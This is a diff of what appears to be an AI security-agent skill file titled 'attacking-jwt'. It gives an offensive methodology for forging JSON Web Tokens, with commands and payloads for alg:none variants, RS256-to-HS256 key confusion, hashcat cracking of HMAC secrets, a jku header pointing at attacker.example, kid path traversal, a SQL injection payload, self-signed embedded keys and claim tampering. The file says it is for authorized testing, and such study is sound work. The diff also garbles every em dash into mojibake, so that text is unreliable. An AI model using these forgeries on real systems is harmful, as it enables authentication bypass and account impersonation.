@@ -1,12 +1,13 @@
----
+﻿---
 name: attacking-jwt
-description: Attack JSON Web Tokens by breaking the server's signature-verification decision — alg:none and its case variants, RS256-to-HS256 key confusion using the public key as an HMAC secret, weak HMAC secret cracking, jku/x5u/kid/jwk header injection, embedded-key self-signing, claim tampering, and algorithm-confusion bugs like the ES256 psychic-signature CVE. Use when a request contains a token starting with eyJ, when an Authorization: Bearer header carries a JWT, or when a JWT sits in a cookie, localStorage, session storage, or query parameter.
+cwe: [CWE-347]
+description: Attack JSON Web Tokens by breaking the server's signature-verification decision â€” alg:none and its case variants, RS256-to-HS256 key confusion using the public key as an HMAC secret, weak HMAC secret cracking, jku/x5u/kid/jwk header injection, embedded-key self-signing, claim tampering, and algorithm-confusion bugs like the ES256 psychic-signature CVE. Use when a request contains a token starting with eyJ, when an Authorization: Bearer header carries a JWT, or when a JWT sits in a cookie, localStorage, session storage, or query parameter.
 verified: 2026-07-26
 ---
 
 # Attacking JWT
 
-A JWT is not a credential you are meant to read — it is a signature-verification
+A JWT is not a credential you are meant to read â€” it is a signature-verification
 decision the server makes on bytes you control. Every field, including the
 `alg` header that tells the server *how* to check the signature, is
 attacker-supplied. The classic failures all come from the server trusting the
@@ -29,14 +30,14 @@ Only against systems you are authorized to test.
 
 ## When NOT to Use
 
-- **The wider web-application methodology** — use `testing-web-applications`
-- **API authentication and authorization generally** — use `testing-apis`
-- **The cryptographic primitives themselves (HMAC, RSA, ECDSA design)** — use
+- **The wider web-application methodology** â€” use `testing-web-applications`
+- **API authentication and authorization generally** â€” use `testing-apis`
+- **The cryptographic primitives themselves (HMAC, RSA, ECDSA design)** â€” use
   `reviewing-cryptography`
-- **The OAuth/OIDC flow that issues the token, redirect_uri and PKCE abuse** —
+- **The OAuth/OIDC flow that issues the token, redirect_uri and PKCE abuse** â€”
   use `attacking-oauth-oidc`
 - **Cloud IAM tokens (AWS STS, GCP, Azure AD access tokens) as an access
-  primitive** — use `exploiting-cloud-platforms`
+  primitive** â€” use `exploiting-cloud-platforms`
 
 ## Decode and Inspect First
 
@@ -54,7 +55,7 @@ echo '<payload>' | tr '_-' '/+' | base64 -d 2>/dev/null; echo
 ```
 
 Read the header offline. Use jwt.io only with a token you are willing to paste
-into a third-party site — for real engagement tokens, decode locally instead.
+into a third-party site â€” for real engagement tokens, decode locally instead.
 Note the `alg`, the `kid`, and any `jku`/`x5u`/`jwk` header. Note whether
 `exp`, `iat`, and `nbf` are present, and what `iss`/`aud` expect. Every one of
 these is a lever below.
@@ -76,7 +77,7 @@ because a case-insensitive compare was never applied. Try each:
 none   None   NONE   nOnE   nonE   NonE
 ```
 
-The resulting token is `base64url(header).base64url(payload).` — header and
+The resulting token is `base64url(header).base64url(payload).` â€” header and
 payload changed, signature empty. Set `role`/`admin`/`sub` to what you want.
 
 ## RS256 to HS256 Key Confusion
@@ -85,7 +86,7 @@ The highest-value JWT bug. The server verifies with a generic
 `verify(token, key)` that picks the algorithm from the token's own header. It
 was configured with an RSA **public** key for RS256. Switch the header to
 `HS256` and the server calls HMAC-SHA256 with that same key as the shared
-secret — and the RSA public key is not secret. Sign your forged token with it.
+secret â€” and the RSA public key is not secret. Sign your forged token with it.
 
 ```bash
 # jwt_tool automates the whole confusion once you have the public key (PEM)
@@ -95,7 +96,7 @@ python3 jwt_tool.py <token> -X k -pk public.pem
 You need the public key in the exact PEM bytes the server holds. Get it from:
 
 ```bash
-# 1. A published JWKS endpoint — convert the JWK to PEM
+# 1. A published JWKS endpoint â€” convert the JWK to PEM
 curl -s https://target/.well-known/jwks.json
 curl -s https://target/jwks.json
 # jwx (or jwt_tool's key tools) turns a JWK into PEM
@@ -110,7 +111,7 @@ openssl s_client -connect target:443 </dev/null 2>/dev/null \
 python3 jwt_forgery.py <token1> <token2>     # CVE-2017-11424; feed a candidate PEM into -X k above
 ```
 
-The PEM must match byte-for-byte, including the trailing newline — a mismatch
+The PEM must match byte-for-byte, including the trailing newline â€” a mismatch
 produces an invalid signature and a false negative. Try the key both with and
 without the final newline.
 
@@ -120,7 +121,7 @@ For HS256/384/512 the signature is `HMAC(secret, header.payload)`. If the
 secret is a guessable string, recover it offline and then sign anything.
 
 ```bash
-# hashcat mode 16500 is JWT-native — feed the whole token
+# hashcat mode 16500 is JWT-native â€” feed the whole token
 hashcat -a 0 -m 16500 token.txt /usr/share/wordlists/rockyou.txt
 hashcat -a 0 -m 16500 token.txt jwt.secrets.list -r rules/best64.rule
 
@@ -136,7 +137,7 @@ Try common and framework-default secrets first: `secret`, `secretkey`,
 python3 jwt_tool.py <token> -I -pc role -pv admin -S hs256 -p '<secret>'
 ```
 
-A recovered signing secret is a full authentication bypass — report it as
+A recovered signing secret is a full authentication bypass â€” report it as
 critical, not as "weak configuration."
 
 ## jku and x5u Header Injection
@@ -155,13 +156,13 @@ python3 jwt_tool.py <token> -X s -ju https://attacker.example/jwks.json
 
 Also test bypasses when there is an allowlist on the `jku` host: the same URL
 parser tricks as SSRF (`@`, `#`, subdomain confusion, open redirects on the
-trusted host). SSRF-style host validation gaps apply directly — see
+trusted host). SSRF-style host validation gaps apply directly â€” see
 `exploiting-ssrf`.
 
 ## kid Header Injection
 
 `kid` selects which key to use and is frequently used to build a file path or a
-database lookup — both are injectable.
+database lookup â€” both are injectable.
 
 ```bash
 # Path traversal to a file with known contents, then sign with those bytes.
@@ -173,7 +174,7 @@ python3 jwt_tool.py <token> -I -hc kid -hv "../../../../dev/null" -S hs256 -p ""
 # A predictable static file (e.g. a public CSS/JS asset) works the same way:
 # fetch its bytes, use them as the HMAC secret.
 
-# SQL injection in the kid lookup — return an attacker-chosen key
+# SQL injection in the kid lookup â€” return an attacker-chosen key
 {"alg":"HS256","kid":"nonexistent' UNION SELECT 'attackerkey'-- -"}
 # then sign with 'attackerkey'
 ```
@@ -185,7 +186,7 @@ shell or file read unsanitized.
 
 A token may carry its own public key in a `jwk` header. A verifier that trusts
 that embedded key instead of its configured key will accept anything you
-self-sign — you supply both the key and the signature.
+self-sign â€” you supply both the key and the signature.
 
 ```bash
 # jwt_tool injects a self-generated jwk and signs with its private half
@@ -200,21 +201,21 @@ server should ignore token-supplied keys entirely.
 Once you can produce a signature the server accepts (via any bug above, or if
 signatures are simply never checked), the claims are yours:
 
-- `sub` / `user_id` — impersonate another principal, including internal IDs
-- `role` / `roles` / `groups` / `scope` / `admin` / `isAdmin` — privilege
+- `sub` / `user_id` â€” impersonate another principal, including internal IDs
+- `role` / `roles` / `groups` / `scope` / `admin` / `isAdmin` â€” privilege
   escalation; try both boolean `true` and string `"true"`, and array vs scalar
-- `exp` — extend a captured token's lifetime; remove it entirely if unenforced
-- `aud` — reuse a token minted for one service against another
-- `iss` — pair with `jku`/`kid` tricks to assert a trusted issuer
-- `nbf` / `iat` — bypass not-before windows
+- `exp` â€” extend a captured token's lifetime; remove it entirely if unenforced
+- `aud` â€” reuse a token minted for one service against another
+- `iss` â€” pair with `jku`/`kid` tricks to assert a trusted issuer
+- `nbf` / `iat` â€” bypass not-before windows
 
 Always test the null case first: does the server reject a token whose signature
 you flipped a single byte in? If not, no forgery skill is required.
 
 ## Algorithm Confusion Beyond RS/HS
 
-- **ES256 (ECDSA)** — the "psychic signature" bug, CVE-2022-21449, affects Java
-  15–18: an ECDSA signature of `r=0, s=0` verifies against any key. A token with
+- **ES256 (ECDSA)** â€” the "psychic signature" bug, CVE-2022-21449, affects Java
+  15â€“18: an ECDSA signature of `r=0, s=0` verifies against any key. A token with
   `alg: ES256` and a signature of two zero values passes on vulnerable JDKs with
   no key knowledge at all.
 
@@ -223,23 +224,23 @@ you flipped a single byte in? If not, no forgery skill is required.
 python3 jwt_tool.py <token> -X p
 ```
 
-- **EdDSA / ES384 / PS256** — the same RS/HS confusion class applies whenever
+- **EdDSA / ES384 / PS256** â€” the same RS/HS confusion class applies whenever
   one verify function serves asymmetric and symmetric algorithms; try swapping
   to any HMAC variant.
-- **Algorithm downgrade** — a token minted with a strong alg accepted when
+- **Algorithm downgrade** â€” a token minted with a strong alg accepted when
   re-presented with a weaker one the server still supports.
 
 ## Token Lifetime and Revocation
 
 Signature aside, stateless JWTs have design weaknesses to probe:
 
-- **No revocation** — a stolen or logged-out token stays valid until `exp`
+- **No revocation** â€” a stolen or logged-out token stays valid until `exp`
   because there is no server-side session to kill. Test whether logout, password
   change, or role change actually invalidates an outstanding token.
-- **Long or absent `exp`** — capture a token and replay it hours or days later.
-- **`exp` not enforced** — strip or backdate `exp` and see if it is checked.
-- **Missing `aud`/`iss` checks** — a token accepted across services or tenants.
-- **Tokens in logs, referrers, URLs** — a JWT in a query string leaks into
+- **Long or absent `exp`** â€” capture a token and replay it hours or days later.
+- **`exp` not enforced** â€” strip or backdate `exp` and see if it is checked.
+- **Missing `aud`/`iss` checks** â€” a token accepted across services or tenants.
+- **Tokens in logs, referrers, URLs** â€” a JWT in a query string leaks into
   access logs, proxies, and `Referer` headers.
 
 ## Rationalizations to Reject
@@ -248,31 +249,31 @@ Signature aside, stateless JWTs have design weaknesses to probe:
   verified how? alg:none, key confusion, and header injection all defeat a
   "signed" token without knowing the real key.
 - *"We use RS256, which is asymmetric and secure."* RS256 is the precondition
-  for the HS256 confusion attack — the public key becomes the HMAC secret.
+  for the HS256 confusion attack â€” the public key becomes the HMAC secret.
 - *"The signing secret is strong enough."* Prove it: run hashcat -m 16500 and
   the common-secret list. "Strong enough" is an untested assumption until it
   survives a crack.
 - *"We block alg:none."* Do you block `None`, `NONE`, and `nOnE`? Blocklists
   that are not case-insensitive miss the variants.
 - *"kid is just an internal key identifier."* It is attacker-supplied input
-  flowing into a file path or SQL query — traversal and injection apply.
+  flowing into a file path or SQL query â€” traversal and injection apply.
 - *"jku points to our own domain."* Validate that with URL-parser and
   open-redirect bypasses before believing it; the same tricks as SSRF work.
 - *"It expires quickly, so replay isn't a concern."* Verify `exp` is actually
-  enforced, and remember there is no revocation — a stolen token is valid for
+  enforced, and remember there is no revocation â€” a stolen token is valid for
   its whole lifetime regardless.
 
 <!-- attack:start -->
 
 ## ATT&CK Coverage
 
-_Generated from `secskills-core/ttp-index.json` — edit that file, then run
+_Generated from `secskills-core/ttp-index.json` â€” edit that file, then run
 `python3 scripts/sync_attack.py --write`. Re-verify IDs against the
 current ATT&CK release before citing them in a report._
 
 **Credential Access** (TA0006)
 
-- [T1606](https://attack.mitre.org/techniques/T1606/) Forge Web Credentials — see also `attacking-oauth-oidc`
+- [T1606](https://attack.mitre.org/techniques/T1606/) Forge Web Credentials â€” see also `attacking-oauth-oidc`
 
 Detection content for any of these: `engineering-detections`. Proactive search: `hunting-threats`. Post-compromise: `responding-to-incidents`.
 
@@ -280,9 +281,9 @@ Detection content for any of these: `engineering-detections`. Proactive search: 
 
 ## References
 
-- `testing-web-applications` — the surrounding web methodology
-- `testing-apis` — API authentication and authorization at large
-- `attacking-oauth-oidc` — the OAuth/OIDC flow that issues the token
-- `reviewing-cryptography` — the HMAC/RSA/ECDSA primitives themselves
-- `reporting-security-findings` — severity when a forgery bypasses auth
+- `testing-web-applications` â€” the surrounding web methodology
+- `testing-apis` â€” API authentication and authorization at large
+- `attacking-oauth-oidc` â€” the OAuth/OIDC flow that issues the token
+- `reviewing-cryptography` â€” the HMAC/RSA/ECDSA primitives themselves
+- `reporting-security-findings` â€” severity when a forgery bypasses auth
 - jwt_tool (ticarpi), hashcat (-m 16500), jwt.io (offline/paste-aware), jwx
